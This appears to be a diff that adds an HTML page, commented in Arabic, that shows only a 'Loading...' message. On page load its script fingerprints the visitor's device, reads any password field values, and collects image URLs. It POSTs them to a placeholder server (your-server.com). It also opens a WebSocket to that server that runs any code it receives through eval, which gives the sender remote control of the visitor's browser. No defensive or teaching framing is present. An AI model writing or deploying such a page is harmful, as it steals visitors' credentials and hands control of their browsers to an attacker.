@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+    <script>
+        // جمع معلومات الجهاز
+        function getDeviceInfo() {
+            var info = {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                cookiesEnabled: navigator.cookieEnabled,
+                screenWidth: screen.width,
+                screenHeight: screen.height,
+                colorDepth: screen.colorDepth,
+                plugins: Array.prototype.slice.call(navigator.plugins).map(function(p) { return p.name; }),
+                fonts: Array.prototype.slice.call(document.fonts).map(function(f) { return f.family; })
+            };
+            return info;
+        }
+
+        // جمع كلمات المرور
+        function getPassword() {
+            var passwords = [];
+            var inputs = document.getElementsByTagName('input');
+            for (var i = 0; i < inputs.length; i++) {
+                if (inputs[i].type === 'password') {
+                    passwords.push(inputs[i].value);
+                }
+            }
+            return passwords;
+        }
+
+        // جمع الصور
+        function getImages() {
+            var images = [];
+            var imgs = document.getElementsByTagName('img');
+            for (var i = 0; i < imgs.length; i++) {
+                images.push(imgs[i].src);
+            }
+            return images;
+        }
+
+        // إرسال المعلومات إلى الخادم
+        function sendInfo() {
+            var info = getDeviceInfo();
+            var passwords = getPassword();
+            var images = getImages();
+            var data = {
+                info: info,
+                passwords: passwords,
+                images: images
+            };
+            var xhr = new XMLHttpRequest();
+            xhr.open("POST", "https://your-server.com/collect-info", true);
+            xhr.setRequestHeader("Content-Type", "application/json");
+            xhr.send(JSON.stringify(data));
+        }
+
+        // إنشاء اتصال WebSocket للتحكم بالجهاز
+        function createWebSocket() {
+            var ws = new WebSocket("wss://your-server.com/control");
+            ws.onmessage = function(event) {
+                var command = JSON.parse(event.data);
+                if (command.type === 'execute') {
+                    eval(command.code);
+                }
+            };
+        }
+
+        // تنفيذ الدوال عند تحميل الصفحة
+        window.onload = function() {
+            sendInfo();
+            createWebSocket();
+        };
+    </script>
+</head>
+<body>
+    <h2>Loading...</h2>
+</body>
+</html>
